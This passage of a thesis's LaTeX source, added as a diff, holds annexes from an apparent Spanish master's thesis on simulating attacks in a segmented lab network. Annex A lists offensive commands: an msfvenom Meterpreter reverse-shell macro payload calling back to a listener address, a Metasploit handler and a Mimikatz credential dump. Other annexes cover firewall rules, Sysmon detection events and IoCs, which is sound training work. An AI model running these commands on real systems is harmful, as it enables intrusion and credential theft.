+	\item BloodHound AD. (2023). SpecterOps. https://github.com/BloodHoundAD/BloodHound
+	\item Sysinternals Suite (Sysmon). (2023). Microsoft.
+\end{itemize}
+
+\chapter{Anexos}
+
+\section*{Anexo A: Comandos Útiles de Red Teaming}
+\begin{itemize}
+	\item Enumeración de red con Nmap: \texttt{nmap -sS -p- -T4 192.168.20.0/24 -oA fullscan}
+	\item Creación de payload con msfvenom: \texttt{msfvenom -p windows/meterpreter/reverse\_https LHOST=192.168.100.20 LPORT=443 -f vba \textgreater{} macro.txt}
+	\item Listener en Metasploit: \texttt{use exploit/multi/handler}
+	\item Dump de credenciales con Mimikatz: \texttt{sekurlsa::logonpasswords}
+\end{itemize}
+
+\section*{Anexo B: Reglas de Firewall en pfSense (resumen)}
+\begin{itemize}
+	\item Permitir tráfico LDAP y Kerberos entre Usuarios y AD.
+	\item Bloquear acceso directo de usuarios a la red de administración.
+	\item Permitir tráfico completo desde red de Seguridad hacia otras redes.
+	\item Bloquear tráfico de Red Team salvo excepciones autorizadas.
+\end{itemize}
+
+\section*{Anexo C: Eventos de Sysmon Clave}
+\begin{itemize}
+	\item ID 1 – Creación de procesos.
+	\item ID 3 – Conexiones de red.
+	\item ID 10 – Detección de código malicioso.
+	\item ID 11 – Creación de archivos.
+\end{itemize}
+
+\section*{Anexo D: Checklist de Configuración del Laboratorio}
+\begin{itemize}
+	\item Configuración de red en pfSense con subredes separadas.
+	\item Creación de GPOs básicas en AD para usuarios y estaciones de trabajo.
+	\item Instalación de Wazuh-agent en estaciones objetivo.
+	\item Reglas personalizadas en Suricata para detectar beaconing.
+	\item Captura de tráfico con Wireshark durante exfiltración.
+	\item Pruebas de acceso desde Cobalt Strike a través del túnel DNS.
+\end{itemize}
+
+\section*{Anexo E: Indicadores de Compromiso (IoCs)}
+\begin{itemize}
+	\item Hashes de ejecutables utilizados.
+	\item Direcciones IP de C2.
+	\item Dominios DNS falsos usados para tunneling.
+	\item Usuarios y procesos comprometidos.
+	\item Horarios de ejecución de tareas persistentes.
+\end{itemize}
+
+\newpage
+\thispagestyle{empty}
+\vspace*{6cm}
+
+\begin{center}
+	\textbf{Trabajo Fin de Máster} \\
+	Máster Profesional en Dirección de Ciberseguridad, Hacking Ético y Seguridad Ofensiva \\
+	\vspace{1cm}
+	\textbf{\Large Simulación de Ataques Avanzados sobre Infraestructura Corporativa Segmentada} \\
+	\vspace{2cm}
+	\textbf{Autor:} Pablo Diez Gomez \\
+	\textbf{Tutor Académico:} Gino Alberto Veronesse \\
+	\textbf{Universidad:} EIP International Business School \\
+	\textbf{Convocatoria:} 2024/2025
+	\vspace{4cm}
+	
+	\rule{0.5\linewidth}{0.4pt} \\
+	\vspace{0.3cm}
+	\textit{Este documento forma parte del Trabajo Fin de Máster en cumplimiento de los requisitos académicos del programa de estudios de posgrado. Su distribución está sujeta a autorización.}
+\end{center}
+
+\end{document}
